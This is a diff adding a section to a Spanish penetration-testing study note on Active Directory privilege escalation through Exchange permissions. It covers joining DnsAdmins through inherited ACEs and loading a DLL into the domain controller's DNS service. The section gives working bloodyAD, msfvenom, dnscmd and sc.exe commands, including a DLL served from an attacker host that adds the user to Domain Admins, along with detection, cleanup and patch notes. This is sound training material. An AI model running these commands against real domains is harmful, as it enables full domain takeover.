@@ -5,12 +5,11 @@ certificacion: CPTS
 area: Active Directory
 fase: Escalada de privilegios
 fecha: 2026-12-04
-actualizado: 2026-12-08
+actualizado: 2026-12-09
 resumen: "Cómo Exchange recibe permisos muy amplios en AD al instalarse. Seis técnicas que permiten escalada de privilegios a Domain Admin, y su estado tras los parches: por qué funciona, explotación manual, detección y defensa."
 tags: [Active Directory, Kerberos, Escalada de privilegios, DCSync, Exchange]
 publicadas: 1
 proximamente:
-  - "Técnica 4: DACL sobre DnsAdmins"
   - "Técnica 5: Public-Information y SPN (Kerberoasting dirigido)"
   - "Técnica 6: Public-Information y altSecurityIdentities"
 ---
@@ -298,3 +297,75 @@ Para poder explotar esta técnica, el requisito imprescindible es obtener *SYSTE
 ### Limpieza
 
 Borra webshells o artefactos que dejen ProxyLogon/ProxyShell, cualquier volcado de LSASS que subieras y las suscripciones EWS creadas. Documenta las cuentas cuyas credenciales quedaron expuestas para que el cliente las rote.
+
+## Técnica 4: DACL sobre DnsAdmins
+
+Sobre el grupo DnsAdmins hay tres ACE heredadas del objeto dominio, es decir, **EWP** puede escribir sus atributos `member` y `managedBy`, y `Exchange Trusted Subsystem` tiene `WriteDacl` sobre el grupo. Esto permite a un miembro de **EWP** añadirse a **DnsAdmins**, y/o a un miembro de **ETS** darse el permiso para añadirse posteriormente también. Además, sumado a que **DnsAdmins** permite, por diseño, cargar una DLL arbitraria en el servicio DNS del DC, que corre como *SYSTEM*. 
+
+La cadena de explotación pasaría desde un grupo de **Exchange** a ejecución como *SYSTEM* en el DC.
+
+### Identificación
+
+Enumerar la **DACL** del grupo **DnsAdmins** buscando las ACE de **EWP**/**ETS**.
+
+En BloodHound lo ves como aristas AddMember / WriteDacl / GenericWrite desde **EXCHANGE WINDOWS PERMISSIONS** o **EXCHANGE TRUSTED SUBSYSTEM** hacia el nodo **DNSADMINS**. Y para el salto final, **DnsAdmins** marcado como grupo con capacidad de cargar DLL en el DC.
+
+### Explotación
+
+1. Si es necesario, añadirse a **EWP** siguiendo los pasos de la técnica 1.
+
+2. Añadirse al grupo **DnsAdmins** usando el WriteProp 'member' de **EWP**
+
+```bash
+bloodyAD -u $USR -p $PASS -d $DOMAIN --host $DC_IP add groupMember "DnsAdmins" "$USR"
+```
+
+3. Re-loguearse para refrescar el token
+
+Con el usuario ya en **DnsAdmins**, se indica al servicio DNS del DC que cargue una DLL (la ruta UNC apunta a nuestro recurso) y se reinicia el servicio:
+
+4. Generamos una DLL maliciosa, por ejemplo utilizando msfvenom
+
+```bash
+msfvenom -p windows/x64/exec CMD='net group "Domain Admins" '$USR' /add /domain' -f dll -o evil.dll
+```
+
+5. Registar la DLL como server-level plugin del DNS
+
+```Powershell
+dnscmd $DC_HOST /config /serverlevelplugindll \\$ATTACKER_IP\share\evil.dll
+```
+
+6. Reiniciar el servicio DNS para que cargue si tenemos permiso para ello, si no esperar a que se reinicie el servicio.
+
+
+```powershell
+sc.exe \\$DC_HOST stop dns
+sc.exe \\$DC_HOST start dns
+```
+
+Al arrancar, `dns.exe` (SYSTEM en el DC) carga la DLL y ejecuta el payload comprometiendo de esta forma el DC.
+
+### Limpieza
+
+Para la limpieza hay que quitar la clave del plugin.
+
+```powershell
+dnscmd $DC_HOST /config /serverlevelplugindll ""
+```
+
+Volver a reinciar el servicio DNS
+
+```powershell
+sc.exe \\$DC_HOST stop dns ; sc.exe \\$DC_HOST start dns
+```
+
+Y eliminar el usuario del grupo **DnsAdmins**
+
+```powershell
+Remove-ADGroupMember -Identity DnsAdmins -Members $USR -Confirm:$false
+```
+
+### Notas del parche
+
+Mitigado en las CU de junio de 2019 (reejecutar /PrepareAD deniega o elimina esas ACE).
